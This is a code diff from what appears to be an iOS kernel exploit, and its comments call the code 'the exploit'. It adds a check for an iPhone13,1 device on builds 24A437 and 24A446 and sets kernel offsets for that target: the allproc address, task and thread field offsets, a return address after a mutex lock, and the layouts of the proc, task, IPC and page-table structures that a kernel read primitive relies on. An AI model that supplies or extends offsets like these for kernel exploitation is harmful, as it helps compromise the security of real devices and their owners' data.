@@ -1,9 +1,34 @@
 #import "rc_compat.h"
 
+#import <sys/sysctl.h>
+
 // 24B156 static address of allproc (kernel __DATA).  Runtime address is
 // static + slide.  Obtained from the XPF-resolved symbol table on device:
 // runtime 0xfffffff050758200 - slide 0x45a98000 = 0xfffffff00acc0200.
 #define RC_ALLPROC_STATIC 0xfffffff00acc0200ULL
+#define RC_ALLPROC_STATIC_13A437 0xfffffff00ad34580ULL
+
+uint64_t gRCTaskExcGuard = 0x5ec;
+uint64_t gRCThreadCtid = 0x4d8;
+uint64_t gRCLrAfterMtxLock = 0xfffffff00a16538cULL;
+
+static BOOL RCCurrentTargetIs13A437(void)
+{
+    char machine[64] = {0};
+    char build[64] = {0};
+    size_t machineSize = sizeof(machine);
+    size_t buildSize = sizeof(build);
+    if (sysctlbyname("hw.machine", machine, &machineSize,
+                     NULL, 0) != 0 ||
+        sysctlbyname("kern.osversion", build, &buildSize,
+                     NULL, 0) != 0) {
+        return NO;
+    }
+    // 24A437 (27.0) and 24A446 (27.0.1) share a byte-identical A14 kernel
+    // and AppleH11ANEInterface, so the H13 kernel-structure layout is shared.
+    return strcmp(machine, "iPhone13,1") == 0 &&
+        (strcmp(build, "24A437") == 0 || strcmp(build, "24A446") == 0);
+}
 
 // 39-bit kernel VA canonicalization used across the exploit (data-PAC bits
 // live above bit 38).
@@ -21,11 +46,13 @@ static BOOL RCKernelPtr(uint64_t v)
 
 void rc_compat_init(uint64_t slide)
 {
+    const BOOL h13 = RCCurrentTargetIs13A437();
     memset(&gSystemInfo, 0, sizeof(gSystemInfo));
     gSystemInfo.kernelConstant.slide = slide;
-    gSystemInfo.kernelSymbol.allproc = RC_ALLPROC_STATIC;
+    gSystemInfo.kernelSymbol.allproc = h13 ?
+        RC_ALLPROC_STATIC_13A437 : RC_ALLPROC_STATIC;
 
-    // struct proc (24B156; task = proc + sizeof(proc) since iOS 16)
+    // struct proc (task = proc + sizeof(proc) since iOS 16)
     gSystemInfo.kernelStruct.proc.pid = 0x60;
     gSystemInfo.kernelStruct.proc.struct_size = 0x768;
 
@@ -33,18 +60,24 @@ void rc_compat_init(uint64_t slide)
     gSystemInfo.kernelStruct.task.itk_space = 0x310;
     gSystemInfo.kernelStruct.task.map = 0x28;
     gSystemInfo.kernelStruct.task.threads = 0x50;
-    gSystemInfo.kernelStruct.task.exc_guard = 0x5ec;
+    // 24A437 moved task_exc_guard and thread ctid by +8.
+    gSystemInfo.kernelStruct.task.exc_guard = h13 ? 0x5f4 : 0x5ec;
 
     // struct _vm_map / pmap
     gSystemInfo.kernelStruct.vm_map.pmap = 0x58;
     gSystemInfo.kernelStruct.pmap.ttep = 0x08;
 
-    // IPC object path (27.2.1): space.is_table 0x48 (SMR), entry ie_object 0,
+    // IPC object path: space.is_table 0x48 (SMR), entry ie_object 0,
     // entry stride 0x18, port.ip_kobject 0x50; name index = name >> 8.
     gSystemInfo.kernelStruct.ipc_space.table = 0x48;
     gSystemInfo.kernelStruct.ipc_entry.object = 0x00;
     gSystemInfo.kernelStruct.ipc_entry.struct_size = 0x18;
     gSystemInfo.kernelStruct.ipc_port.kobject = 0x50;
+
+    gRCTaskExcGuard = h13 ? 0x5f4 : 0x5ec;
+    gRCThreadCtid = h13 ? 0x4e0 : 0x4d8;
+    gRCLrAfterMtxLock = h13 ? 0xfffffff00a1ae358ULL :
+        0xfffffff00a16538cULL;
 }
 
 int kreadbuf(uint64_t va, void *out, size_t len)
